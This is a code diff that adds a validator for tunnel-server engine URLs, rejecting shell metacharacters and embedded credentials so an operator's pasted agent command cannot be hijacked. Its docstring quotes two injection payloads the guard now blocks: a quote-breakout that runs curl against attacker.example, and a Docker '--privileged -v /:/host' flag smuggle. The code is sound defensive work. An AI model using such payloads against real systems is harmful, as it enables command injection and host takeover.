@@ -49,6 +49,7 @@ stored string rather than in DNS, and stays a save-time refusal.
 from __future__ import annotations
 
 import ipaddress
+import re
 import socket
 from dataclasses import dataclass
 from urllib.parse import urlparse
@@ -299,6 +300,53 @@ def validate_engine_url(url: str, *, allow_private: bool = True) -> EngineUrlVer
     # outside the private tier is enough for a request to leave the machine in the clear.
     public = any(_address_tier(ipaddress.ip_address(info[4][0])) == "public" for info in infos)
     return EngineUrlVerdict(scheme=parsed.scheme, host=host, public=public)
+
+
+# What a tunnel server's `ENGINE_URL` may not contain (#951): whitespace, the quoting and expansion
+# characters a shell acts on, and the control bytes a terminal obeys rather than displays. These are the
+# characters that end a quoted argument or begin a new flag, and this value is written into a command an
+# operator pastes.
+_URL_SHELL_UNSAFE = re.compile(r"[\s\"'`$\\;|&<>()\x00-\x1f\x7f]")
+
+
+def validate_tunnel_engine_url(url: str) -> None:
+    """Shape-check a **tunnel** server's engine URL (#951). Raises :class:`ValueError`.
+
+    This router never dials that string: the agent on the inference host does, so loopback is the normal
+    value and :func:`validate_engine_url` — whose whole job is what *this process* may connect to — has
+    nothing to say about it. Validation therefore ran only on direct rows, and the review found both a
+    quote-breakout payload (`http://127.0.0.1:8000" ; curl https://attacker.example/x #`) and a
+    Docker-flag payload (`x" --privileged -v /:/host "`) accepted for a tunnel row.
+
+    So this asks shape questions only: an http(s) URL with a host, no credentials (#275's rule, which has
+    no excuse on a row this router never dials either), something httpx could parse if it ever were dialled
+    (#260), and none of the characters a shell would act on. **No DNS lookup** — the answer belongs to the
+    inference host, and resolving it here would also put a name the caller controls through this machine's
+    resolver for a URL this machine never connects to.
+
+    A row written before this guard existed is left alone: the agent dials whatever it was given, and
+    re-saving is what brings the row into shape, exactly as the direct guard above grandfathers.
+    """
+    parsed = urlparse(url)
+    if parsed.scheme not in ("http", "https"):
+        raise ValueError(
+            f"engine_url scheme must be http or https (got {parsed.scheme or 'none'})"
+        )
+    if parsed.username or parsed.password:
+        raise ValueError(
+            "engine_url must not carry credentials; set an engine API key instead"
+        )
+    if not parsed.hostname:
+        raise ValueError("engine_url must include a host")
+    if _URL_SHELL_UNSAFE.search(url):
+        raise ValueError(
+            "engine_url must not contain whitespace, quotes or shell metacharacters: this value is "
+            "written into the agent command an operator copies off the page and pastes into a shell"
+        )
+    try:
+        httpx.URL(url)
+    except httpx.InvalidURL as exc:
+        raise ValueError(f"engine_url is not a URL the agent can dial: {exc}") from exc
 
 
 def policy_violation(url: str) -> str | None:
